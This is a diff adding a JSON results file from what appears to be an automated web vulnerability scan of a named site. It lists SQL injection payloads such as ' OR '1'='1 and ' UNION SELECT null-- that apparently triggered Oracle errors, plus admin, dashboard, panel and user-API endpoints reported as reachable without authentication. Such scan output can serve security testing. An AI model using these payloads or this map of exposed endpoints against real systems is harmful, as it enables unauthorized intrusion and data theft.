@@ -1,0 +1,74 @@
+[
+  {
+    "id": 1,
+    "type": "SQL_INJECTION",
+    "severity": "HIGH",
+    "detail": "SQL error exposed: oracle",
+    "url": "https://www.tusipe.com/?id=' OR '1'='1",
+    "payload": "' OR '1'='1",
+    "timestamp": "2026-01-15T16:15:53.315046"
+  },
+  {
+    "id": 2,
+    "type": "SQL_INJECTION",
+    "severity": "HIGH",
+    "detail": "SQL error exposed: oracle",
+    "url": "https://www.tusipe.com/?id=admin'--",
+    "payload": "admin'--",
+    "timestamp": "2026-01-15T16:15:55.419329"
+  },
+  {
+    "id": 3,
+    "type": "SQL_INJECTION",
+    "severity": "HIGH",
+    "detail": "SQL error exposed: oracle",
+    "url": "https://www.tusipe.com/?id=' UNION SELECT null--",
+    "payload": "' UNION SELECT null--",
+    "timestamp": "2026-01-15T16:15:57.616574"
+  },
+  {
+    "id": 4,
+    "type": "AUTH_BYPASS",
+    "severity": "CRITICAL",
+    "detail": "Endpoint protegido accesible: /admin",
+    "url": "https://www.tusipe.com/admin",
+    "payload": "Direct access",
+    "timestamp": "2026-01-15T16:16:05.436390"
+  },
+  {
+    "id": 5,
+    "type": "AUTH_BYPASS",
+    "severity": "CRITICAL",
+    "detail": "Endpoint protegido accesible: /dashboard",
+    "url": "https://www.tusipe.com/dashboard",
+    "payload": "Direct access",
+    "timestamp": "2026-01-15T16:16:07.128412"
+  },
+  {
+    "id": 6,
+    "type": "AUTH_BYPASS",
+    "severity": "CRITICAL",
+    "detail": "Endpoint protegido accesible: /api/users",
+    "url": "https://www.tusipe.com/api/users",
+    "payload": "Direct access",
+    "timestamp": "2026-01-15T16:16:08.811938"
+  },
+  {
+    "id": 7,
+    "type": "AUTH_BYPASS",
+    "severity": "CRITICAL",
+    "detail": "Endpoint protegido accesible: /panel",
+    "url": "https://www.tusipe.com/panel",
+    "payload": "Direct access",
+    "timestamp": "2026-01-15T16:16:10.494811"
+  },
+  {
+    "id": 8,
+    "type": "AUTH_BYPASS",
+    "severity": "CRITICAL",
+    "detail": "Endpoint protegido accesible: /admin.php",
+    "url": "https://www.tusipe.com/admin.php",
+    "payload": "Direct access",
+    "timestamp": "2026-01-15T16:16:12.204772"
+  }
+]
